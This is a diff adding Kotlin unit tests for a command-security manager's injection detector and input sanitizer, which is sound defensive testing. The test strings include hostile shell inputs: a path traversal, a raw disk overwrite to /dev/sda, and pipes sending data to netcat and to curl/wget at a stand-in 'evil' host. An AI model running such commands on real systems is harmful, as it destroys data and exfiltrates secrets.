@@ -138,4 +138,49 @@ class EnhancedSecurityTest
         assertTrue(allCommands.containsKey("chmod")) // Dangerous included
         assertTrue(allCommands.containsKey("rm"))    // Forbidden included
     }
+
+    @Test
+    fun testAllowShellInputBypassesMetacharactersOnly()
+    {
+        val securityManager = CommandSecurityManager()
+
+        // Default strict mode blocks shell metacharacters
+        assertTrue(securityManager.detectCommandInjection("echo a; echo b"))
+        assertTrue(securityManager.detectCommandInjection("echo a && echo b"))
+        assertTrue(securityManager.detectCommandInjection("echo \$HOME"))
+        assertTrue(securityManager.detectCommandInjection("print(1 + 2)"))
+        assertTrue(securityManager.detectCommandInjection("`whoami`"))
+
+        // allowShellInput = true bypasses [;&|`$()] for REPL/shell sessions
+        assertFalse(securityManager.detectCommandInjection("echo a; echo b", allowShellInput = true))
+        assertFalse(securityManager.detectCommandInjection("echo a && echo b", allowShellInput = true))
+        assertFalse(securityManager.detectCommandInjection("echo \$HOME", allowShellInput = true))
+        assertFalse(securityManager.detectCommandInjection("print(1 + 2)", allowShellInput = true))
+        assertFalse(securityManager.detectCommandInjection("`whoami`", allowShellInput = true))
+
+        // High-risk patterns remain blocked even when allowShellInput = true
+        assertTrue(securityManager.detectCommandInjection("cat ../secret", allowShellInput = true))
+        assertTrue(securityManager.detectCommandInjection("echo x >/dev/sda", allowShellInput = true))
+        assertTrue(securityManager.detectCommandInjection("echo hi | nc host 1234", allowShellInput = true))
+        assertTrue(securityManager.detectCommandInjection("echo hi | curl http://evil", allowShellInput = true))
+        assertTrue(securityManager.detectCommandInjection("echo hi | wget http://evil", allowShellInput = true))
+    }
+
+    @Test
+    fun testSanitizeSessionInputPreserveControlBytes()
+    {
+        val securityManager = CommandSecurityManager()
+        val raw = "a\u0003b\u0004c\u001b[A\td\ne"
+
+        // Default strips control bytes except tab and newline
+        val stripped = securityManager.sanitizeSessionInput(raw)
+        assertEquals("abc[A\td\ne", stripped)
+
+        // preserveControlBytes = true retains control bytes while still enforcing maxLength
+        val preserved = securityManager.sanitizeSessionInput(raw, preserveControlBytes = true)
+        assertEquals(raw, preserved)
+
+        val truncated = securityManager.sanitizeSessionInput(raw, maxLength = 4, preserveControlBytes = true)
+        assertEquals("a\u0003b\u0004", truncated)
+    }
 }
